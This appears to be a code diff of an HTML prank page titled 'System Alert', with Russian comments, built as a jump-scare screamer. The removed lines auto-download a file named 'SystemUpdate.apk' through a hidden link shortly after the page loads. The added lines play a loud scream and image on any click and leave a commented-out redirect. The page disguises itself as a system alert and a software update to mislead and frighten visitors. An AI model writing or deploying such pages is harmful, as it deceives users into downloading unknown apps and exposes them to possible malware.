@@ -4,28 +4,26 @@
     <meta charset="UTF-8">
     <title>System Alert</title>
     <style>
-        body { margin: 0; padding: 0; background: black; overflow: hidden; }
+        body { margin: 0; padding: 0; background: black; overflow: hidden; cursor: pointer; }
         img { width: 100vw; height: 100vh; object-fit: cover; position: absolute; top: 0; left: 0; }
     </style>
 </head>
 <body>
     <!-- Картинка скримера -->
-    <img src="screamer.jpg" alt="Alert">
+    <img src="kot_screamer.gif" alt="Alert">
     
     <!-- Звук крика -->
-    <audio id="scream" src="cry.mp3" preload="auto"></audio>
+    <audio id="scream" src="witch_screamer_loud.wav" preload="auto"></audio>
 
     <script>
-        // Запуск через 200 мс после загрузки
-        setTimeout(function() {
+        // Запуск при клике на любой участок экрана
+        document.body.addEventListener('click', function() {
             // 1. Играем звук
             document.getElementById('scream').play();
             
-            // 2. Скачиваем APK
-            var link = document.createElement('a');
-            link.href = 'SystemUpdate.apk'; // Файл должен лежать в той же папке
-            link.download = 'SystemUpdate.apk';
-            document.body.appendChild(link);
-            link.click();
-            document.body.removeChild(link);
-        }, 2
+            // 2. (Опционально) Можно перенаправить на другую ссылку, если нужно
+            // window.location.href = 'https://ссылка_на_что_то';
+        });
+    </script>
+</body>
+</html>
